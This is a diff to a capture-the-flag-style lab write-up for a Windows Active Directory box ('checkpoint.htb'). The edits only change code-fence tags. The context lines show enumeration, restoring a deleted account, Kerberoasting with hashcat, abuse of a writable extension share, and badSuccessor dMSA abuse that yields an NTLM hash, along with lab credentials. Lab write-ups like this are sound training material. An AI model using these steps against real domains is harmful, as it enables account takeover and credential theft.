@@ -40,7 +40,7 @@ nmap -sVC -p53,88,135,139,389,445,464,636,3268,3269,5985,9389,49664,49670,49671,
 ```
 
 **Relevant output:**
-```
+```text
 PORT      STATE SERVICE           VERSION
 53/tcp    open  domain            Simple DNS Plus
 88/tcp    open  kerberos-sec      Microsoft Windows Kerberos (server time: 2026-06-14 03:56:23Z)
@@ -86,7 +86,7 @@ bloodyad -d checkpoint.htb -u alex.turner -p 'Checkpoint2024!' --host 10.129.23.
   get object "alex.turner" --attr memberOf
 ```
 
-```
+```text
 Employees
 IT-Staff
 ```
@@ -101,7 +101,7 @@ bloodyad -d checkpoint.htb -u alex.turner -p 'Checkpoint2024!' --host 10.129.23.
   get writable --otype USER
 ```
 
-```
+```text
 distinguishedName: CN=Mark Davies\0ADEL:2217e877-e2a2-47d7-91d4-99ede36f367e,CN=Deleted Objects,DC=checkpoint,DC=htb
 permission: WRITE
 ```
@@ -156,7 +156,7 @@ bloodyad -d checkpoint.htb -u alex.turner -p 'Checkpoint2024!' --host 10.129.23.
   set object "mark.davies" userAccountControl -v 512
 ```
 
-```
+```text
 [+] mark.davies's userAccountControl has been updated
 ```
 
@@ -217,7 +217,7 @@ The resulting hash starts with `$krb5tgs$23$` (RC4).
 hashcat -m 13100 -a 0 hash_rc4.txt /usr/share/wordlists/rockyou.txt --force
 ```
 
-```
+```text
 $krb5tgs$23$*mark.davies$CHECKPOINT.HTB$...:Checkpoint2024!
 ```
 
@@ -233,7 +233,7 @@ smbmap -H 10.129.23.75 -u 'mark.davies' -p 'Checkpoint2024!'
 ```
 
 **Output**
-```
+```text
 DevDrop   READ, WRITE   VS Code extensions share — approved .vsix packages (VS Code engine 1.118.0)
 ```
 
@@ -296,7 +296,7 @@ whoami
 ```
 
 **Output**
-```
+```text
 checkpoint\ryan.brooks
 ```
 ### Uplaod Sharphound
@@ -342,7 +342,7 @@ nxc ldap checkpoint.htb -u alex.turner -p 'Checkpoint2024!' -M badsuccessor
 ```
 
 **Output**
-```
+```text
 BADSUCCE... 10.129.46.221   389    DC01             [+] Found domain controller with operating system Windows Server 2025: 10.129.46.221 (DC01.checkpoint.htb)
 BADSUCCE... 10.129.46.221   389    DC01             [+] Found 2 results
 BADSUCCE... 10.129.46.221   389    DC01             alex.turner (S-1-5-21-3129162710-3498938529-1807524340-1101), OU=Employees,DC=checkpoint,DC=htb
@@ -366,7 +366,7 @@ get writable --right WRITE
 ```
 
 **Output**
-```
+```text
 distinguishedName: CN=S-1-5-11,CN=ForeignSecurityPrincipals,DC=checkpoint,DC=htb
 permission: WRITE
 
@@ -392,7 +392,7 @@ add badSuccessor evilDMSA6 \
 ```
 
 **Output**
-```
+```text
 # svc_deploy hash
 RC4: e16081eb077aca74bdbf8af12af43ac9
 ```
@@ -415,7 +415,7 @@ cd "memory forensics"
 mget *
 ```
 **Output**
-```
+```text
 ```
 
 ### Dump Creds from vmware snapshot
